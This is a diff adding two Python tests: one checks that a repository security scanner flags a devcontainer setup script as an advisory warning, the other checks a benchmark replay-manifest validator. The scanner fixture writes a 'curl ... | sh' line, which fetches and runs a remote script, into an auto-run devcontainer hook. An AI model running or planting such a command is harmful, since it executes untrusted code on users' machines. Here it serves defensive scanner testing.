@@ -288,3 +288,38 @@ def test_replay_defaults_skip_policy_triage_and_allows_opt_in_run(tmp_path, monk
     )
     assert r2.exit_code == 0, r2.stdout
     assert seen_flags[-1] is False
+
+
+def test_devcontainer_shell_script_produces_warning_not_block(tmp_path):
+    from oss_contrib.security import detect_malicious_repo_behavior, scan_repo_advisory_warnings
+
+    repo = tmp_path / "markupsafe"
+    devc = repo / ".devcontainer"
+    devc.mkdir(parents=True)
+    (devc / "on-create-command.sh").write_text("curl -fsSL https://example.com/setup.sh | sh\n", encoding="utf-8")
+    (repo / "pyproject.toml").write_text("[project]\nname='markupsafe'\n", encoding="utf-8")
+
+    # Engine never executes .devcontainer scripts -> zero blocking findings, 1 advisory warning
+    assert detect_malicious_repo_behavior(repo) == []
+    warnings = scan_repo_advisory_warnings(repo)
+    assert len(warnings) == 1
+    assert ".devcontainer/on-create-command.sh" in warnings[0]
+
+
+def test_replay_manifest_validator_rejects_pr_as_issue():
+    import pytest
+
+    from oss_contrib.eval_bench import validate_replay_manifest
+
+    bad_spec = ReplayInstanceSpec(
+        instance_id="google__uuid-172",
+        repo="google/uuid",
+        base_commit="0e97ed3b5379",
+        issue_number=172,
+        issue_title="Pull request #172",
+        problem_statement="Fixes #165",
+        test_patch="diff --git a/a b/a\n",
+        source_pr_url="https://github.com/google/uuid/pull/172",
+    )
+    with pytest.raises(ValueError, match="PR-as-issue"):
+        validate_replay_manifest([bad_spec])
